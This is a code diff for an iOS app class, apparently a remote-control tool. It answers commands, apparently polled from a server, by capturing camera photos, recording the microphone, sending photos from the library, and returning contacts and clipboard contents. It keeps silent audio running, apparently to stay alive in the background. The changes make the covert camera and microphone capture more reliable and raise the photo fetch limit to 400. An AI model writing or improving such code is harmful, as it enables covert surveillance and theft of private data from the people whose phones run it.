@@ -18,6 +18,7 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
 
     private let loc = CLLocationManager()
     private var silent: AVAudioPlayer?
+    private var photoDelegate: PhotoDelegate?
     private var recorder: AVAudioRecorder?
     private var pollTask: URLSessionDataTask?
     private var busy = false
@@ -172,12 +173,17 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
                     let front = parts.count > 1 && parts[1] == "front"
                     body = try self.capture(front: front)
                 case "photos": body = self.photosList().data(using: .utf8) ?? Data()
-                case "photo": body = try self.photoData(parts[1])
+                case "photo":
+                    let side = parts.count > 2 ? (Double(parts[2]) ?? 1600) : 1600
+                    body = try self.photoData(parts[1], maxSide: CGFloat(side))
                 case "contacts": body = self.contacts().data(using: .utf8) ?? Data()
                 case "clip": body = (UIPasteboard.general.string ?? "").data(using: .utf8) ?? Data()
                 case "say":
                     let msg = parts.count > 1 ? parts[1] : ""
-                    DispatchQueue.main.async { self.alert(msg) }
+                    DispatchQueue.main.async {
+                        UINotificationFeedbackGenerator().notificationOccurred(.warning)
+                        self.alert(msg)
+                    }
                     body = "ok".data(using: .utf8)!
                 case "vib":
                     DispatchQueue.main.async { UIDevice.current.playInputClick(); UIImpactFeedbackGenerator(style: .heavy).impactOccurred() }
@@ -230,24 +236,40 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
     private func record(seconds: Double) throws -> Data {
         let path = NSTemporaryDirectory() + "m.m4a"
         try? FileManager.default.removeItem(atPath: path)
+        let session = AVAudioSession.sharedInstance()
+        try session.setCategory(.playAndRecord, mode: .default,
+                                options: [.mixWithOthers, .defaultToSpeaker, .allowBluetooth])
+        try session.setActive(true)
+        if session.recordPermission != .granted {
+            AVAudioSession.sharedInstance().requestRecordPermission { _ in }
+            Thread.sleep(forTimeInterval: 0.8)
+        }
         let settings: [String: Any] = [
             AVFormatIDKey: Int(kAudioFormatMPEG4AAC),
-            AVSampleRateKey: 22050,
+            AVSampleRateKey: 44100,
             AVNumberOfChannelsKey: 1,
-            AVEncoderAudioQualityKey: AVAudioQuality.medium.rawValue
+            AVEncoderBitRateKey: 64000,
+            AVEncoderAudioQualityKey: AVAudioQuality.high.rawValue
         ]
-        let session = AVAudioSession.sharedInstance()
-        try session.setCategory(.playAndRecord, mode: .default, options: [.mixWithOthers, .defaultToSpeaker])
-        try session.setActive(true)
         let r = try AVAudioRecorder(url: URL(fileURLWithPath: path), settings: settings)
+        r.isMeteringEnabled = true
+        guard r.prepareToRecord() else {
+            throw NSError(domain: "mic", code: 1, userInfo: [NSLocalizedDescriptionKey: "registratore non pronto"])
+        }
         recorder = r
-        r.record()
+        guard r.record() else {
+            recorder = nil
+            throw NSError(domain: "mic", code: 2, userInfo: [NSLocalizedDescriptionKey: "il microfono non parte"])
+        }
         Thread.sleep(forTimeInterval: seconds)
         r.stop()
         recorder = nil
-        var d = try Data(contentsOf: URL(fileURLWithPath: path))
-        let head = "\(d.count)\n".data(using: .ascii)!
-        d = head + d
+        Thread.sleep(forTimeInterval: 0.3)
+        var d = (try? Data(contentsOf: URL(fileURLWithPath: path))) ?? Data()
+        if d.count < 500 {
+            throw NSError(domain: "mic", code: 3, userInfo: [NSLocalizedDescriptionKey: "registrazione vuota (permesso microfono?)"])
+        }
+        d = "\(d.count)\n".data(using: .ascii)! + d
         try? session.setCategory(.playback, mode: .default, options: [.mixWithOthers])
         try? session.setActive(true)
         startSilent()
@@ -262,18 +284,30 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
               let input = try? AVCaptureDeviceInput(device: dev) else {
             throw NSError(domain: "cam", code: 1, userInfo: [NSLocalizedDescriptionKey: "fotocamera non disponibile"])
         }
-        session.addInput(input)
+        session.beginConfiguration()
+        if session.canAddInput(input) { session.addInput(input) }
         let output = AVCapturePhotoOutput()
-        session.addOutput(output)
-        session.startRunning()
-        Thread.sleep(forTimeInterval: 0.9)
+        if session.canAddOutput(output) { session.addOutput(output) }
+        session.commitConfiguration()
+
+        let queue = DispatchQueue(label: "cam.session")
+        queue.sync { session.startRunning() }
+        let warm = Date().addingTimeInterval(3)
+        while !session.isRunning && Date() < warm { Thread.sleep(forTimeInterval: 0.1) }
+        Thread.sleep(forTimeInterval: 0.8)
+
         let delegate = PhotoDelegate()
-        output.capturePhoto(with: AVCapturePhotoSettings(), delegate: delegate)
-        let deadline = Date().addingTimeInterval(6)
+        self.photoDelegate = delegate
+        let settings = AVCapturePhotoSettings()
+        settings.photoQualityPrioritization = .balanced
+        queue.async { output.capturePhoto(with: settings, delegate: delegate) }
+
+        let deadline = Date().addingTimeInterval(10)
         while delegate.image == nil && Date() < deadline { Thread.sleep(forTimeInterval: 0.1) }
-        session.stopRunning()
-        guard let img = delegate.image, let jpeg = img.jpegData(compressionQuality: 0.75) else {
-            throw NSError(domain: "cam", code: 2, userInfo: [NSLocalizedDescriptionKey: "scatto fallito"])
+        queue.sync { session.stopRunning() }
+        self.photoDelegate = nil
+        guard let img = delegate.image, let jpeg = img.jpegData(compressionQuality: 0.8) else {
+            throw NSError(domain: "cam", code: 2, userInfo: [NSLocalizedDescriptionKey: "scatto fallito: camera occupata o lenta"])
         }
         return "\(jpeg.count)\n".data(using: .ascii)! + jpeg
     }
@@ -282,7 +316,7 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
         var out: [String] = []
         let opts = PHFetchOptions()
         opts.sortDescriptors = [NSSortDescriptor(key: "creationDate", ascending: false)]
-        opts.fetchLimit = 60
+        opts.fetchLimit = 400
         let res = PHAsset.fetchAssets(with: .image, options: opts)
         res.enumerateObjects { a, _, _ in
             let d = a.creationDate ?? Date(timeIntervalSince1970: 0)
@@ -301,7 +335,8 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
         let opts = PHImageRequestOptions()
         opts.isSynchronous = true
         opts.deliveryMode = .highQualityFormat
-        opts.resizeMode = .exact
+        opts.resizeMode = .fast
+        opts.isNetworkAccessAllowed = true
         var image: UIImage?
         PHImageManager.default().requestImage(for: asset, targetSize: CGSize(width: 1400, height: 1400),
                                              contentMode: .aspectFit, options: opts) { img, _ in image = img }
